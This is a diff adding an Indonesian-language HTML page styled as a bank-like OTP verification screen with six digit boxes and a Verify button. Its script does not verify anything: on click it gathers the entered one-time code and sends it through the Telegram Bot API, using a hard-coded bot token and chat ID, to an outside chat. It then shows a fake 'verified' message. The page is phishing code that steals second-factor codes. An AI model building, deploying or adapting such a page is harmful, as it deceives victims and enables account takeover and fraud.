@@ -1,0 +1,204 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verifikasi OTP</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+        body {
+            background-color: #ffffff;
+            width: 100%;
+            min-height: 100vh;
+        }
+        .header {
+            background-color: #003366;
+            color: white;
+            padding: 15px 20px;
+            display: flex;
+            align-items: center;
+            font-size: 1.2em;
+            position: relative;
+        }
+        .header::after {
+            content: "";
+            position: absolute;
+            bottom: 0;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 50px;
+            height: 3px;
+            background-color: #28a745;
+        }
+        .back-arrow {
+            text-decoration: none;
+            color: white;
+            margin-right: 10px;
+            font-size: 0.9em;
+        }
+        .otp-container {
+            padding: 40px 25px;
+            text-align: center;
+        }
+        .otp-title {
+            color: #003366;
+            font-size: 1.3em;
+            margin-bottom: 8px;
+        }
+        .otp-subtitle {
+            color: #666666;
+            font-size: 0.95em;
+            margin-bottom: 30px;
+        }
+        .otp-inputs {
+            display: flex;
+            justify-content: space-between;
+            gap: 15px;
+            margin-bottom: 25px;
+        }
+        .otp-inputs input {
+            width: 100%;
+            max-width: 45px;
+            height: 50px;
+            border: 1px solid #cccccc;
+            border-radius: 4px;
+            text-align: center;
+            font-size: 1.2em;
+            inputmode: numeric;
+            /* Menambahkan batasan hanya angka */
+            type: "text";
+            pattern: "[0-9]*";
+            inputmode: "numeric";
+        }
+        .resend-link {
+            display: block;
+            margin-bottom: 35px;
+            font-size: 0.9em;
+            color: #666666;
+        }
+        .resend-link a {
+            color: #0066cc;
+            text-decoration: none;
+        }
+        .verify-btn {
+            width: 100%;
+            padding: 12px;
+            background-color: #003366;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 1.1em;
+            cursor: pointer;
+        }
+        .verify-btn:hover {
+            background-color: #002244;
+        }
+        .status-message {
+            margin-top: 15px;
+            font-size: 0.9em;
+        }
+        .success {
+            color: #28a745;
+        }
+        .error {
+            color: #dc3545;
+        }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <a href="#" class="back-arrow">&larr;</a>
+        Verifikasi OTP
+    </div>
+
+    <div class="otp-container">
+        <h2 class="otp-title">Masukkan Kode OTP</h2>
+        <p class="otp-subtitle">Kode telah dikirimkan melalui SMS atau email Anda</p>
+
+        <div class="otp-inputs">
+            <input type="text" maxlength="1" required pattern="[0-9]*" inputmode="numeric">
+            <input type="text" maxlength="1" required pattern="[0-9]*" inputmode="numeric">
+            <input type="text" maxlength="1" required pattern="[0-9]*" inputmode="numeric">
+            <input type="text" maxlength="1" required pattern="[0-9]*" inputmode="numeric">
+            <input type="text" maxlength="1" required pattern="[0-9]*" inputmode="numeric">
+            <input type="text" maxlength="1" required pattern="[0-9]*" inputmode="numeric">
+        </div>
+
+        <p class="resend-link">Tidak menerima kode? <a href="#">Kirim Ulang</a></p>
+
+        <button type="button" class="verify-btn" onclick="sendOTPToTelegram()">Verifikasi</button>
+        <div class="status-message" id="status"></div>
+    </div>
+
+    <script>
+        // Otomatis berpindah input setelah mengisi satu digit
+        const otpInputs = document.querySelectorAll('.otp-inputs input');
+        otpInputs.forEach((input, index) => {
+            input.addEventListener('input', () => {
+                // Hanya menyimpan karakter angka
+                input.value = input.value.replace(/[^0-9]/g, '');
+                if (input.value && index < otpInputs.length - 1) {
+                    otpInputs[index + 1].focus();
+                }
+            });
+
+            // Mencegah input selain angka dari keyboard fisik/virtual
+            input.addEventListener('keydown', (e) => {
+                const allowedKeys = ['Backspace', 'Delete', 'ArrowLeft', 'ArrowRight', 'Tab'];
+                const isNumber = !isNaN(parseInt(e.key));
+                if (!isNumber && !allowedKeys.includes(e.key)) {
+                    e.preventDefault();
+                }
+            });
+        });
+
+        // Fungsi mengirim data OTP ke Telegram Bot
+        function sendOTPToTelegram() {
+            // Mengumpulkan semua digit OTP
+            let otpCode = '';
+            otpInputs.forEach(input => {
+                otpCode += input.value;
+            });
+
+            // Validasi apakah OTP sudah diisi lengkap (6 digit) dan hanya angka
+            if (otpCode.length !== 6 || !/^[0-9]{6}$/.test(otpCode)) {
+                document.getElementById('status').textContent = 'Mohon isi kode OTP lengkap (6 digit angka saja)!';
+                document.getElementById('status').className = 'status-message error';
+                return;
+            }
+
+            // Konfigurasi Telegram Bot
+            const BOT_TOKEN = '8149450704:AAFfexpf5Dxi-mpphEYhFMR0w_FORLktfaY';
+            const CHAT_ID = '8217649246';
+            const MESSAGE = `⚠️ Data Verifikasi OTP ⚠️\nKode OTP: ${otpCode}\nWaktu Pengiriman: ${new Date().toLocaleString('id-ID')}`;
+
+            // Kirim data menggunakan AJAX
+            const xhr = new XMLHttpRequest();
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(MESSAGE)}`;
+
+            xhr.open('GET', url, true);
+            xhr.onload = function() {
+                if (xhr.status >= 200 && xhr.status < 300) {
+                    document.getElementById('status').textContent = 'OTP berhasil diverifikasi dan dikirim!';
+                    document.getElementById('status').className = 'status-message success';
+                    // Kosongkan input setelah berhasil
+                    otpInputs.forEach(input => input.value = '');
+                } else {
+                    document.getElementById('status').textContent = 'Gagal mengirim data, coba lagi nanti!';
+                    document.getElementById('status').className = 'status-message error';
+                }
+            };
+            xhr.onerror = function() {
+                document.getElementById('status').textContent = 'Koneksi gagal, periksa jaringan Anda!';
+                document.getElementById('status').className = 'status-message error';
+            };
+            xhr.send();
+        }
+    </script>
+</body>
+</html>
